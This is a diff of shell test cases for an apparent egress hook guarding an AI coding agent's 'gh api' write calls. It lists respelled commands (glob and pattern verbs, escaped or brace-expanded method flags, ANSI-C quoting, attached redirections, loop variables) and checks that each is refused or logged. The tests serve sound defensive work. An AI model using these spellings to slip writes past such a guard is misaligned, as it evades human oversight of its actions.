+e007_sp_rowarm "AC-E007-MU-LB-REPL-PATH: the replace string beside another positional operand (bash, zsh) is recorded as a possible write, and refused at enforce" \
+  "echo x | xargs -I{} gh api {} ${E007_W_NO}" "${E007_MU_ROW}|{}|-" "$E007_W_E" 2 1 0
+e007_sp_arm "AC-E007-MU-NEAR-REPL1: one replace-string operand and no method (bash, zsh) is a read, and stays allowed with no row on both copies" \
+  "echo ${E007_W_NO} | xargs -I{} gh api {}" "$E007_W_S" 0 0 0 "$E007_W_E" 0 0 0
+# U2 and U3 in a while-read loop, and a method or an operand held in a variable.
+e007_sp_rowarm "AC-E007-MU-RL-METHOD: a while-read loop supplying the method and the path (bash, zsh) is recorded as a possible write, and refused at enforce" \
+  'while read -r m p; do gh api -X "$m" "$p"; done < args.txt' "${E007_MU_ROW}|\$p|-" "$E007_W_E" 2 1 0
+e007_sp_rowarm "AC-E007-MU-RL-METHOD-PATH: a while-read loop supplying only the method, beside a literal unlisted path (bash, zsh), is recorded as a possible write, and refused at enforce" \
+  "while read -r m; do gh api -X \"\$m\" ${E007_W_NO}; done < args.txt" "${E007_MU_ROW}|${E007_W_NO}|-" "$E007_W_E" 2 1 0
+e007_sp_rowarm "AC-E007-MU-RL-LINE: a while-read loop supplying a whole operand line, unquoted (bash, zsh), is recorded as a possible write, and refused at enforce" \
+  'cat args.txt | while read -r l; do gh api $l; done' "${E007_MU_ROW}|\$l|-" "$E007_W_E" 2 1 0
+e007_sp_rowarm "AC-E007-MU-VAR-METHOD: a method value held in a variable, separate from its flag (bash, zsh), is recorded as a possible write, and refused at enforce" \
+  "gh api -X \"\$M\" ${E007_W_NO}" "${E007_MU_ROW}|${E007_W_NO}|-" "$E007_W_E" 2 1 0
+e007_sp_rowarm "AC-E007-MU-VAR-METHOD-ATTACHED: a method value held in a variable, attached to its flag (bash, zsh), is recorded as a possible write, and refused at enforce" \
+  "gh api -X\$M ${E007_W_NO}" "${E007_MU_ROW}|${E007_W_NO}|-" "$E007_W_E" 2 1 0
+e007_sp_rowarm "AC-E007-MU-VAR-METHOD-LONG: a method value held in a variable, in the long flag's attached form (bash, zsh), is recorded as a possible write, and refused at enforce" \
+  "gh api --method=\$M ${E007_W_NO}" "${E007_MU_ROW}|${E007_W_NO}|-" "$E007_W_E" 2 1 0
+e007_sp_rowarm "AC-E007-MU-VAR-METHOD-SUBST: a method value from a command substitution (bash, zsh) is recorded as a possible write, and refused at enforce" \
+  "gh api -X \"\$(cat m.txt)\" ${E007_W_NO}" "${E007_MU_ROW}|${E007_W_NO}|-" "$E007_W_E" 2 1 0
+e007_sp_rowarm "AC-E007-MU-VAR-OPERAND: a single expansion-led operand (bash, zsh) is recorded as a possible write — a quoted read of this shape records too, the declared quoting limit — and refused at enforce" \
+  'gh api $ARGS' "${E007_MU_ROW}|\$ARGS|-" "$E007_W_E" 2 1 0
+e007_sp_rowarm "AC-E007-MU-VAR-OPERAND-BESIDE: an expansion-led operand beside a literal path (bash, zsh) is recorded as a possible write, and refused at enforce" \
+  "gh api ${E007_W_NO} \$EXTRA" "${E007_MU_ROW}|${E007_W_NO}|-" "$E007_W_E" 2 1 0
+# Precedence and the allowlist: what must not move.
+e007_sp_rowarm "AC-E007-MU-DETERMINED: a determined write whose path is a loop variable (bash, zsh) keeps its own cause, unresolvable, and is never recorded as undeterminable" \
+  'while read -r p; do gh api -X POST "$p"; done < args.txt' "shadow|unresolvable|\$p|-" "$E007_W_E" 2 1 0
+e007_sp_arm "AC-E007-MU-OKPATH: a variable method beside a visible allowlisted literal path (bash, zsh) is allowed with no row on both copies, as its determined-write spelling is" \
+  "while read -r m; do gh api -X \"\$m\" ${E007_W_OK}; done < args.txt" "$E007_W_S" 0 0 0 "$E007_W_E" 0 0 0
+# The cause on the row, and the refusal at enforce.
+_mu_why=""
+e007_w_run "$E007_W_S" "echo E007MUSENTINEL | xargs -n 3 gh api"
+_mu_log="${E007_W_S}/.claude/hooks/egress-warn-log.jsonl"
+{ [ "$E007_D_EXIT" = 0 ] && [ "$E007_D_WRN" = 1 ] && [ "$E007_D_BLK" = 0 ]; } || _mu_why="${_mu_why} exit=${E007_D_EXIT} rows+${E007_D_WRN} refusals+${E007_D_BLK}, want 0 +1 +0;"
+_mu_keys="$(/usr/bin/jq -s -c 'last | keys' "$_mu_log" 2>/dev/null)"
+[ "$_mu_keys" = '["cause","hook","path","phase","pos","reason","rule","tool","ts"]' ] || _mu_why="${_mu_why} row keys ${_mu_keys:-none};"
+_mu_val="$(/usr/bin/jq -s -r 'last | "\(.rule)|\(.cause)|\(.path)|\(.pos)"' "$_mu_log" 2>/dev/null)"
+[ "$_mu_val" = "BLOCK-EGRESS-007|method-undeterminable|unknown|look-ahead" ] || _mu_why="${_mu_why} row ${_mu_val:-none};"
+_mu_hit="$(e007_v_count E007MUSENTINEL "$_mu_log")"; _mu_ctl="$(e007_v_count method-undeterminable "$_mu_log")"
+{ [ "$_mu_hit" = 0 ] && [ "$_mu_ctl" -ge 1 ]; } || _mu_why="${_mu_why} sentinel lines=${_mu_hit} (want 0) cause lines=${_mu_ctl} (want at least 1);"
+if [ -z "$_mu_why" ]; then
+  e007_d_pass "AC-E007-MU-CAUSE: the possible-write row carries the rule, the cause method-undeterminable, the path field and the locator position, the ADR-205 key set and no command text (bash, zsh)"
+else
+  e007_d_fail "AC-E007-MU-CAUSE: the possible-write row carries the cause, the path and the position, and no command text" "$_mu_why"
+fi
+_mu_why=""
+e007_w_run "$E007_W_E" "gh api -X \"\$M\" ${E007_W_NO}"
+{ [ "$E007_D_EXIT" = 2 ] && [ "$E007_D_BLK" = 1 ] && [ "$E007_D_WRN" = 0 ]; } || _mu_why="${_mu_why} exit=${E007_D_EXIT} refusals+${E007_D_BLK} rows+${E007_D_WRN}, want 2 +1 +0;"
+_mu_ev="$(/usr/bin/jq -s -r 'last | .evidence // ""' "$(e007_v_blk "$E007_W_E")" 2>/dev/null)"
+[ "$_mu_ev" = "path=${E007_W_NO} cause=method-undeterminable" ] || _mu_why="${_mu_why} evidence ${_mu_ev:-none};"
+/usr/bin/grep -q 'spell the method and path in the command' <<<"$E007_D_ERR" || _mu_why="${_mu_why} the remediation does not ask for the method and path;"
+! /usr/bin/grep -qi 'allowlist' <<<"$E007_D_ERR" || _mu_why="${_mu_why} the remediation offers an allowlist entry;"
+/usr/bin/grep -q 'BLOCK-EGRESS-007' <<<"$E007_D_ERR" || _mu_why="${_mu_why} the refusal is not BLOCK-EGRESS-007;"
+if [ -z "$_mu_why" ]; then
+  e007_d_pass "AC-E007-MU-ENFORCE: at enforce a possible write is refused under its own cause, with a remediation that asks for the method and path in the command and offers no allowlist entry (bash, zsh)"
+else
+  e007_d_fail "AC-E007-MU-ENFORCE: a possible write is refused under its own cause, with its own remediation" "${_mu_why} stderr: ${E007_D_ERR}"
+fi
+
+# ---- AC-E007-K4*, K5* and the paren forms: a command word the shell resolves from a pattern ----
+#
+# zsh reads a command word `=word` as the path of `word` (K4; in bash it names no command, so the
+# reading is a strict over-read there). A basename holding a pattern character is read as the verb
+# when the verb's two characters match it (K5), in bash and zsh wherever the pattern matches an
+# installed path; the match runs against the verb, never the filesystem. zsh reads a group attached
+# to a word as part of its pattern, and a run of such groups is read as `*` before segmentation, so
+# the pattern step reads the whole word. Each is refused at the head of a segment on day one and
+# recorded behind a prefix word, as a respelled verb is. Near controls stay as they were.
+e007_sp_arm "AC-E007-K5-CTL: the plain-form write to an unlisted path is refused on both copies — the twin every K4, K5 and paren arm reads against" \
+  "gh api -X POST ${E007_W_NO}" "$E007_W_S" 2 1 0 "$E007_W_E" 2 1 0
+e007_sp_arm "AC-E007-K4-HEAD: an equals-command verb at the head (zsh) is read, and the write refused on day one" \
+  "=gh api -X POST ${E007_W_NO}" "$E007_W_S" 2 1 0 "$E007_W_E" 2 1 0
+e007_sp_rowarm "AC-E007-K4-PREFIX: an equals-command verb behind a prefix word (zsh) is recorded at the shipped phase and refused at enforce" \
+  "env =gh api -X POST ${E007_W_NO}" "shadow|not-allowlisted|${E007_W_NO}|-" "$E007_W_E" 2 1 0
+e007_sp_arm "AC-E007-K5-HEAD-BRACKET: a verb with a bracket-class pattern (bash, zsh) is read, and the write refused on day one" \
+  "g[h] api -X POST ${E007_W_NO}" "$E007_W_S" 2 1 0 "$E007_W_E" 2 1 0
+e007_sp_arm "AC-E007-K5-HEAD-QUESTION: a verb with a single-character wildcard (bash, zsh) is read, and the write refused on day one" \
+  "g? api -X POST ${E007_W_NO}" "$E007_W_S" 2 1 0 "$E007_W_E" 2 1 0
+e007_sp_arm "AC-E007-K5-HEAD-STAR: a verb with a string wildcard (bash, zsh) is read, and the write refused on day one" \
+  "g* api -X POST ${E007_W_NO}" "$E007_W_S" 2 1 0 "$E007_W_E" 2 1 0
+e007_sp_arm "AC-E007-K5-HEAD-PATH: an absolute verb path whose basename is a pattern (bash, zsh) is read, and the write refused on day one" \
+  "/usr/local/bin/[g]h api -X POST ${E007_W_NO}" "$E007_W_S" 2 1 0 "$E007_W_E" 2 1 0
+e007_sp_arm "AC-E007-K5-HEAD-NOLETTER: a letter-free pattern verb (bash, zsh) is read, and the write refused on day one" \
+  "* api -X POST ${E007_W_NO}" "$E007_W_S" 2 1 0 "$E007_W_E" 2 1 0
+e007_sp_arm "AC-E007-K5-HEAD-BRACESPLIT: a letter-free pattern verb before a brace-split subcommand (bash, zsh) is read, and the write refused on day one" \
+  "?? a{p,}i -X POST ${E007_W_NO}" "$E007_W_S" 2 1 0 "$E007_W_E" 2 1 0
+e007_sp_rowarm "AC-E007-K5-PREFIX: a pattern verb behind a prefix word (bash, zsh) is recorded at the shipped phase and refused at enforce" \
+  "env g[h] api -X POST ${E007_W_NO}" "shadow|not-allowlisted|${E007_W_NO}|-" "$E007_W_E" 2 1 0
+e007_sp_arm "AC-E007-K5-NEAR: a pattern the verb cannot match (bash, zsh) stays allowed with no row" \
+  "x? api -X POST ${E007_W_NO}" "$E007_W_S" 0 0 0 "$E007_W_E" 0 0 0
+e007_sp_arm "AC-E007-K5-READ: a pattern verb before a read (bash, zsh) stays allowed with no row" \
+  "g? api ${E007_W_NO}" "$E007_W_S" 0 0 0 "$E007_W_E" 0 0 0
+e007_sp_arm "AC-E007-K5-OKPATH: a pattern verb writing to an allowlisted path (bash, zsh) stays allowed with no row" \
+  "g? api -X POST ${E007_W_OK}" "$E007_W_S" 0 0 0 "$E007_W_E" 0 0 0
+e007_sp_arm "AC-E007-K5-PAREN-QUAL: a qualifier group attached to an absolute verb path (zsh) is read, and the write refused on day one" \
+  "/usr/local/bin/gh(*) api -X POST ${E007_W_NO}" "$E007_W_S" 2 1 0 "$E007_W_E" 2 1 0
+e007_sp_arm "AC-E007-K5-PAREN-GROUP: a group that splits the verb's letters (zsh) is read, and the write refused on day one" \
+  "g(h) api -X POST ${E007_W_NO}" "$E007_W_S" 2 1 0 "$E007_W_E" 2 1 0
+e007_sp_arm "AC-E007-K5-PAREN-ALT: an alternation group ending the verb (zsh) is read, and the write refused on day one" \
+  "g(h|x) api -X POST ${E007_W_NO}" "$E007_W_S" 2 1 0 "$E007_W_E" 2 1 0
+e007_sp_arm "AC-E007-K5-PAREN-PATTERN: a pattern verb with a qualifier group (zsh) is read, and the write refused on day one" \
+  "g?(.) api -X POST ${E007_W_NO}" "$E007_W_S" 2 1 0 "$E007_W_E" 2 1 0
+e007_sp_arm "AC-E007-K5-PAREN-LEAD: an alternation group leading the verb path's last component (zsh) is read, and the write refused on day one" \
+  "/usr/bin/(g|x)h api -X POST ${E007_W_NO}" "$E007_W_S" 2 1 0 "$E007_W_E" 2 1 0
+e007_sp_arm "AC-E007-K5-PAREN-PAIR: two adjacent groups on the verb (zsh) are read, and the write refused on day one" \
+  "g(h)(x) api -X POST ${E007_W_NO}" "$E007_W_S" 2 1 0 "$E007_W_E" 2 1 0
+e007_sp_arm "AC-E007-K5-PAREN-DIR: an alternation group as a directory component of the verb path (zsh) is read, and the write refused on day one" \
+  "/usr/(bin|x)/gh api -X POST ${E007_W_NO}" "$E007_W_S" 2 1 0 "$E007_W_E" 2 1 0
+e007_sp_arm "AC-E007-K5-PAREN-ALTQUAL: an alternation group followed by a qualifier group (zsh) is read, and the write refused on day one" \
+  "g(h|x)(.) api -X POST ${E007_W_NO}" "$E007_W_S" 2 1 0 "$E007_W_E" 2 1 0
+e007_sp_rowarm "AC-E007-K5-PAREN-PREFIX: a group on the verb behind a prefix word (zsh) is recorded at the shipped phase and refused at enforce" \
+  "env g(h) api -X POST ${E007_W_NO}" "shadow|not-allowlisted|${E007_W_NO}|-" "$E007_W_E" 2 1 0
+e007_sp_arm "AC-E007-K5-PAREN-FUNCDEF: a function definition around a read (zsh) stays allowed with no row — an empty group is left as written" \
+  "f() { gh api ${E007_W_NO}; }" "$E007_W_S" 0 0 0 "$E007_W_E" 0 0 0
+e007_sp_arm "AC-E007-K5-PAREN-SUBSHELL: a subshell around a read (zsh) stays allowed with no row — a group that opens a word is left as written" \
+  "(gh api ${E007_W_NO})" "$E007_W_S" 0 0 0 "$E007_W_E" 0 0 0
+e007_sp_arm "AC-E007-K5-PAREN-CMDSUB: a command substitution around a read (zsh) stays allowed with no row — a group after \$ is left as written" \
+  "echo \$(gh api ${E007_W_NO})" "$E007_W_S" 0 0 0 "$E007_W_E" 0 0 0
+e007_sp_arm "AC-E007-K5-PAREN-ARGQUAL: a qualifier group on an allowlisted path operand (zsh) stays allowed with no row" \
+  "gh api -X POST ${E007_W_OK}(.)" "$E007_W_S" 0 0 0 "$E007_W_E" 0 0 0
+e007_sp_arm "AC-E007-K5-PAREN-ALTREAD: an alternation group on the verb before a read (zsh) stays allowed with no row" \
+  "g(h|x) api ${E007_W_NO}" "$E007_W_S" 0 0 0 "$E007_W_E" 0 0 0
+e007_sp_arm "AC-E007-K5-PAREN-OKPATH: a group on the verb writing to an allowlisted path (zsh) stays allowed with no row" \
+  "g(h) api -X POST ${E007_W_OK}" "$E007_W_S" 0 0 0 "$E007_W_E" 0 0 0
+
+# ---- AC-E007-K10*: a redirection written against the word before it ----
+#
+# In every operator family the program receives the text before the operator, digits included,
+# in bash and in zsh. The strip splits such a word: the text before the operator stays as the word,
+# and the redirection leaves. So the verb, the subcommand, a method value and an attached method
+# flag written against an operator are read (a tightening: refused at the head, recorded behind a
+# prefix word), and a path written against one is read as the path it is (a declared precision
+# movement: an exact-allowlisted path is allowed, as its plain twin is). An operator whose target is
+# not inside the segment — the segmenter cut the word at the parenthesis of a process substitution —
+# is content, and the PROCSUB holds keep the shell's own reading. The both-streams operator `&>` is
+# read for the head positions; a path written against it keeps its refusal, because its sentinel is
+# the scanner's stand-in for a quoted space too, and a quoted trailing space is not an allowlisted
+# path (BOTH-PATH and QSPACE). These arms run on their own copies, whose allowlist carries one exact
+# path row beside the glob row, so the precision movement can be observed.
+E007_K10_OKX="repos/v-test-owner/v-test-repo/pulls"
+E007_K10_S="${E007_W_BASE}/k10s"; e007_w_copy "$E007_K10_S"
+E007_K10_E="${E007_W_BASE}/k10e"; e007_w_copy "$E007_K10_E" "$E007_W_X_PHASE"
+/usr/bin/printf '%s\n' "$E007_V_ALLOW" "$E007_K10_OKX" > "${E007_K10_S}/.claude/egress-allowlist.txt"
+/usr/bin/printf '%s\n' "$E007_V_ALLOW" "$E007_K10_OKX" > "${E007_K10_E}/.claude/egress-allowlist.txt"
+e007_sp_arm "AC-E007-K10-CTL: the plain-form write to an unlisted path is refused, and to the exact-allowlisted path allowed, on both copies (bash, zsh) — the twins every K10 arm reads against" \
+  "gh api -X POST ${E007_W_NO}" "$E007_K10_S" 2 1 0 "$E007_K10_E" 2 1 0
+e007_sp_arm "AC-E007-K10-CTL-OK: the plain-form write to the exact-allowlisted path is allowed on both copies (bash, zsh)" \
+  "gh api -X POST ${E007_K10_OKX}" "$E007_K10_S" 0 0 0 "$E007_K10_E" 0 0 0
+# The tightenings: a head word written against an operator is read.
+e007_sp_arm "AC-E007-K10-CMDWORD: the verb written against an output redirection (bash, zsh) is read, and the write refused on day one" \
+  "gh>/dev/null api -X POST ${E007_W_NO}" "$E007_K10_S" 2 1 0 "$E007_K10_E" 2 1 0
+e007_sp_arm "AC-E007-K10-SUB: the subcommand written against an output redirection (bash, zsh) is read, and the write refused on day one" \
+  "gh api>/dev/null -X POST ${E007_W_NO}" "$E007_K10_S" 2 1 0 "$E007_K10_E" 2 1 0
+e007_sp_arm "AC-E007-K10-METHOD: a method value written against an output redirection (bash, zsh) is read, and the write refused on day one" \
+  "gh api -X POST>/dev/null ${E007_W_NO}" "$E007_K10_S" 2 1 0 "$E007_K10_E" 2 1 0
+e007_sp_arm "AC-E007-K10-FLAG: an attached method flag written against an output redirection (bash, zsh) is read, and the write refused on day one" \
+  "gh api -XPOST>/dev/null ${E007_W_NO}" "$E007_K10_S" 2 1 0 "$E007_K10_E" 2 1 0
+e007_sp_rowarm "AC-E007-K10-PREFIX: a prefix word written against an output redirection (bash, zsh) is read, and the write behind it recorded at the shipped phase and refused at enforce" \
+  "env>/dev/null gh api -X POST ${E007_W_NO}" "shadow|not-allowlisted|${E007_W_NO}|-" "$E007_K10_E" 2 1 0
+e007_sp_arm "AC-E007-K10-HEAD-BOTH: the verb written against the both-streams operator (bash, zsh) is read, and the write refused on day one" \
+  "gh&>/dev/null api -X POST ${E007_W_NO}" "$E007_K10_S" 2 1 0 "$E007_K10_E" 2 1 0
+# The declared precision movements: the exact-allowlisted path written against an operator.
+e007_sp_arm "AC-E007-K10-PREC-OUTPUT: the exact-allowlisted path written against an output redirection (bash, zsh) is allowed, as its plain twin is" \
+  "gh api -X POST ${E007_K10_OKX}>/dev/null" "$E007_K10_S" 0 0 0 "$E007_K10_E" 0 0 0
+e007_sp_arm "AC-E007-K10-PREC-OUTPUT-SPACED: the exact-allowlisted path written against an output operator whose target is the next word (bash, zsh) is allowed, as its plain twin is" \
+  "gh api -X POST ${E007_K10_OKX}> /dev/null" "$E007_K10_S" 0 0 0 "$E007_K10_E" 0 0 0
+e007_sp_arm "AC-E007-K10-PREC-APPEND: the exact-allowlisted path written against an append redirection (bash, zsh) is allowed, as its plain twin is" \
+  "gh api -X POST ${E007_K10_OKX}>>log" "$E007_K10_S" 0 0 0 "$E007_K10_E" 0 0 0
+e007_sp_arm "AC-E007-K10-PREC-CLOBBER: the exact-allowlisted path written against a clobber redirection (bash, zsh) is allowed, as its plain twin is" \
+  "gh api -X POST ${E007_K10_OKX}>|log" "$E007_K10_S" 0 0 0 "$E007_K10_E" 0 0 0
+e007_sp_arm "AC-E007-K10-PREC-INPUT: the exact-allowlisted path written against an input redirection (bash, zsh) is allowed, as its plain twin is" \
+  "gh api -X POST ${E007_K10_OKX}<in.txt" "$E007_K10_S" 0 0 0 "$E007_K10_E" 0 0 0
+e007_sp_arm "AC-E007-K10-PREC-HERESTRING: the exact-allowlisted path written against a here-string (bash, zsh) is allowed, as its plain twin is" \
+  "gh api -X POST ${E007_K10_OKX}<<<x" "$E007_K10_S" 0 0 0 "$E007_K10_E" 0 0 0
+e007_sp_arm "AC-E007-K10-PREC-DUP: the exact-allowlisted path written against a descriptor-duplicating redirection (bash, zsh) is allowed, as its plain twin is" \
+  "gh api -X POST ${E007_K10_OKX}>&2" "$E007_K10_S" 0 0 0 "$E007_K10_E" 0 0 0
+# The holds.
+e007_sp_arm "AC-E007-K10-BOTH-PATH: the exact-allowlisted path written against the both-streams operator (bash, zsh) stays refused — its sentinel is also a quoted space's, so the precision movement is withheld" \
+  "gh api -X POST ${E007_K10_OKX}&>/dev/null" "$E007_K10_S" 2 1 0 "$E007_K10_E" 2 1 0
+e007_sp_arm "AC-E007-K10-QSPACE: the exact-allowlisted path with a quoted trailing space, written against an output redirection (bash, zsh), stays refused — the path carries the space" \
+  "gh api -X POST \"${E007_K10_OKX} \">/dev/null" "$E007_K10_S" 2 1 0 "$E007_K10_E" 2 1 0
+e007_sp_arm "AC-E007-K10-DIGIT: digits written between the allowlisted path and the operator stay in the word (bash, zsh), so the write stays refused" \
+  "gh api -X POST ${E007_K10_OKX}2>/dev/null" "$E007_K10_S" 2 1 0 "$E007_K10_E" 2 1 0
+e007_sp_arm "AC-E007-K10-NOTALLOW: an unlisted path written against an output redirection (bash, zsh) stays refused" \
+  "gh api -X POST ${E007_W_NO}>/dev/null" "$E007_K10_S" 2 1 0 "$E007_K10_E" 2 1 0
+e007_sp_arm "AC-E007-K10-READ: a read whose path is written against an output redirection (bash, zsh) stays allowed with no row" \
+  "gh api ${E007_W_NO}>/dev/null" "$E007_K10_S" 0 0 0 "$E007_K10_E" 0 0 0
+e007_sp_arm "AC-E007-K10-QUOTED: a quoted operator after the allowlisted path is content (bash, zsh), so the write stays refused" \
+  "gh api -X POST \"${E007_K10_OKX}>/dev/null\"" "$E007_K10_S" 2 1 0 "$E007_K10_E" 2 1 0
+e007_sp_arm "AC-E007-K10-PROCSUB-IN: the exact-allowlisted path with an attached input process substitution (bash, zsh) stays refused — the shell passes another path" \
+  "gh api -X POST ${E007_K10_OKX}<(echo x)" "$E007_K10_S" 2 1 0 "$E007_K10_E" 2 1 0
+e007_sp_arm "AC-E007-K10-PROCSUB-OUT: the exact-allowlisted path with an attached output process substitution (bash, zsh) stays refused — the shell passes another path" \
+  "gh api -X POST ${E007_K10_OKX}>(cat)" "$E007_K10_S" 2 1 0 "$E007_K10_E" 2 1 0
+e007_sp_arm "AC-E007-K10-PROCSUB-UNLISTED: an unlisted path with an attached process substitution (bash, zsh) stays refused" \
+  "gh api -X POST ${E007_W_NO}<(echo x)" "$E007_K10_S" 2 1 0 "$E007_K10_E" 2 1 0
+e007_sp_arm "AC-E007-K10-PROCSUB-LEAD: a process substitution ahead of the exact-allowlisted path (bash, zsh) stays refused — the shell passes another path" \
+  "gh api -X POST <(echo x)${E007_K10_OKX}" "$E007_K10_S" 2 1 0 "$E007_K10_E" 2 1 0
+e007_sp_arm "AC-E007-K10-PROCSUB-GLOB: the glob-allowlisted path with an attached process substitution (bash, zsh) stays allowed — the real path is inside the glob row" \
+  "gh api -X POST ${E007_W_OK}<(echo x)" "$E007_K10_S" 0 0 0 "$E007_K10_E" 0 0 0
+
+# ---- AC-E007-K11* and K9: a flag word or a method value the shell respells ----
+#
+# The operand walk reads an escaped or brace-expanded flag word, and the separate value of a method
+# flag, as the words the shell passes (bash, zsh), by the command word's own brace and escape steps
+# and never the case fold. At the head of a segment the write is refused on day one, behind a prefix
+# word it is recorded, as each plain twin is (MU-CTL and the head walk's prefix rows). A field flag
+# respelled is an implicit write, recorded at the shipped phase as its plain twin is. A respelled
+# read method stays a read. A brace group with an empty alternative attached to the method flag
+# passes a later method word too (`-XPOST -X <path>`, `--method=POST --method=`), and gh takes the
+# last method it is given [INFERRED from its flag parser; the argument vector each shell passes is
+# observed], so neither spelling is read as a write: those two stay allowed, and are raised as a
+# decision — the strict reading would treat any write method among repeated method flags as a write.
+e007_sp_arm "AC-E007-K11-ESC-METHOD: an escaped separate method value (bash, zsh) is read, and the write refused on day one" \
+  "gh api -X P\\OST ${E007_W_NO}" "$E007_W_S" 2 1 0 "$E007_W_E" 2 1 0
+e007_sp_arm "AC-E007-K11-ESC-METHOD-LONG: an escaped method value in the long flag's attached form (bash, zsh) is read, and the write refused on day one" \
+  "gh api --method=P\\OST ${E007_W_NO}" "$E007_W_S" 2 1 0 "$E007_W_E" 2 1 0
+e007_sp_arm "AC-E007-K11-BRACE-METHOD: a brace-expanded separate method value (bash, zsh) is read, and the write refused on day one" \
+  "gh api -X {POST,} ${E007_W_NO}" "$E007_W_S" 2 1 0 "$E007_W_E" 2 1 0
+e007_sp_arm "AC-E007-K11-ESC-FLAG: an escaped method flag (bash, zsh) is read, and the write refused on day one" \
+  "gh api \\-X POST ${E007_W_NO}" "$E007_W_S" 2 1 0 "$E007_W_E" 2 1 0
+e007_sp_arm "AC-E007-K11-BRACE-FLAG: a method flag and its value in one brace group (bash, zsh) are read, and the write refused on day one" \
+  "gh api {-X,POST} ${E007_W_NO}" "$E007_W_S" 2 1 0 "$E007_W_E" 2 1 0
+e007_sp_arm "AC-E007-K11-CLUSTER: an escaped method value after a clustered method flag (bash, zsh) is read, and the write refused on day one" \
+  "gh api -iX P\\OST ${E007_W_NO}" "$E007_W_S" 2 1 0 "$E007_W_E" 2 1 0
+e007_sp_rowarm "AC-E007-K11-ESC-FIELD: an escaped field flag (bash, zsh) is read as an implicit write, recorded at the shipped phase and refused at enforce" \
+  "gh api ${E007_W_NO} \\-f a=1" "shadow|not-allowlisted|${E007_W_NO}|-" "$E007_W_E" 2 1 0
+e007_sp_rowarm "AC-E007-K11-BRACE-FIELD: a field flag and its value in one brace group (bash, zsh) are read as an implicit write, recorded at the shipped phase and refused at enforce" \
+  "gh api ${E007_W_NO} {-f,a=1}" "shadow|not-allowlisted|${E007_W_NO}|-" "$E007_W_E" 2 1 0
+for _k11 in "ESC-METHOD|-X P\\OST ${E007_W_NO}" "BRACE-METHOD|-X {POST,} ${E007_W_NO}" "ESC-FLAG|\\-X POST ${E007_W_NO}" \
+  "BRACE-FLAG|{-X,POST} ${E007_W_NO}" "ESC-FIELD|${E007_W_NO} \\-f a=1" "BRACE-FIELD|${E007_W_NO} {-f,a=1}"; do
+  e007_sp_rowarm "AC-E007-K11-${_k11%%|*}-PREFIX: the same respelling behind a prefix word (bash, zsh) is recorded at the shipped phase and refused at enforce" \
+    "env gh api ${_k11#*|}" "shadow|not-allowlisted|${E007_W_NO}|-" "$E007_W_E" 2 1 0
+done
+e007_sp_arm "AC-E007-K11-NEAR-READ: an escaped read method (bash, zsh) stays a read, allowed with no row on both copies" \
+  "gh api -X G\\ET ${E007_W_NO}" "$E007_W_S" 0 0 0 "$E007_W_E" 0 0 0
+e007_sp_arm "AC-E007-K11-BRACE-ATTACHED: a brace group with an empty alternative attached to the method flag passes a later method word that takes the path (bash, zsh); read as gh's last method, it stays allowed with no row" \
+  "gh api -X{POST,} ${E007_W_NO}" "$E007_W_S" 0 0 0 "$E007_W_E" 0 0 0
+e007_sp_arm "AC-E007-K11-BRACE-LONG: a brace group with an empty alternative in the long method flag passes a later, empty method (bash, zsh); read as gh's last method, it stays allowed with no row" \
+  "gh api --method={POST,} ${E007_W_NO}" "$E007_W_S" 0 0 0 "$E007_W_E" 0 0 0
+e007_sp_arm "AC-E007-K11-PATH-ASIS: a path operand that carries a brace group is read as written, never respelled (bash, zsh), so an unresolved authority stays unresolved" \
+  "gh api -X POST {o,p}/x/issues" "$E007_W_S" 2 1 0 "$E007_W_E" 2 1 0
+# K9: an ANSI-C span carrying an escape outside the decoded set, which zsh reads with the backslash
+# dropped, at each operand position the walk reads a method or a field from.
+for _k9 in "METHOD|-X \$'P\\OST' ${E007_W_NO}" "ATTACHED|-X\$'P\\OST' ${E007_W_NO}" "LONG|--method \$'P\\OST' ${E007_W_NO}" \
+  "LONG-ATTACHED|--method=\$'P\\OST' ${E007_W_NO}" "FLAG|\$'\\-X' POST ${E007_W_NO}"; do
+  e007_sp_arm "AC-E007-K9-WRITE-${_k9%%|*}: an ANSI-C span outside the decoded set, read by zsh as a write, at this operand position (zsh), is read, and the write refused on day one" \
+    "gh api ${_k9#*|}" "$E007_W_S" 2 1 0 "$E007_W_E" 2 1 0
+done
+e007_sp_rowarm "AC-E007-K9-WRITE-FIELD: an ANSI-C span outside the decoded set, read by zsh as a field flag (zsh), is an implicit write, recorded at the shipped phase and refused at enforce" \
+  "gh api ${E007_W_NO} \$'\\-f' a=1" "shadow|not-allowlisted|${E007_W_NO}|-" "$E007_W_E" 2 1 0
+e007_sp_arm "AC-E007-K9-NEAR: an ANSI-C span outside the decoded set read by zsh as a read method (zsh) stays allowed with no row" \
+  "gh api -X \$'G\\ET' ${E007_W_NO}" "$E007_W_S" 0 0 0 "$E007_W_E" 0 0 0
 
 # ---- AC-E007-T* (#8315, DT pass 2): the fast path's cost is linear in the command ----
 #
@@ -3093,7 +3454,7 @@ e007_sp_arm "AC-E007-SP-F5: \$'g'\$'h' api -X POST <unlisted> — the verb as tw
 # replaces, the bracket class and three single-character substitutions alike, so the strip is
 # now one linear pass: one pass of tr in the C locale, which deletes the same three bytes. EQ
 # holds its output byte for byte against the bracket class on a dense input, beside a near miss
-# that keeps `$` and must differ. T1 to T6 run the whole sandbox hook on large benign commands
+# that keeps `$` and must differ. T1 to T6 (and T7 to T24, below) run the whole sandbox hook on large benign commands
 # (no gh, one `$` a line) at several sizes, in en_US.UTF-8 and in C, under a watchdog: each must
 # finish inside the budget and allow. T-CTL is the instrument's sensitivity: the same hook with its
 # fast-strip line set back to the bracket class, on a large command in UTF-8, must be stopped at
@@ -3179,6 +3540,33 @@ for _t_loc in en_US.UTF-8 C; do
     fi
   done
 done
+# T7 to T24 hold the gate's further alternatives the same way: one benign shape per alternative — a
+# pattern character next to a verb letter, the literal subcommand, a glob character with a brace —
+# each admitted by its own alternative and by no other, so the whole scan runs on it.
+# e007_t_shape <bytes> <line> <file> — the line, repeated to exactly <bytes> bytes.
+e007_t_shape() {
+  L="$2" /usr/bin/awk -v n="$1" 'BEGIN { l = ENVIRON["L"] "\n"; s = ""
+    while (length(s) < n) s = s l; printf "%s", substr(s, 1, n) }' > "$3"
+}
+for _t_kb in 10 20 40; do
+  e007_t_shape $(( _t_kb * 1024 )) 'echo the quick brown fox lists log[12] over one lazy dog' "${E007_T_R}/adjacent${_t_kb}.cmd"
+  e007_t_shape $(( _t_kb * 1024 )) 'echo the quick brown fox reads the api notes over one lazy dog' "${E007_T_R}/subcommand${_t_kb}.cmd"
+  e007_t_shape $(( _t_kb * 1024 )) 'echo the quick brown fox lists *.{md,txt} over one lazy dog' "${E007_T_R}/globbrace${_t_kb}.cmd"
+done
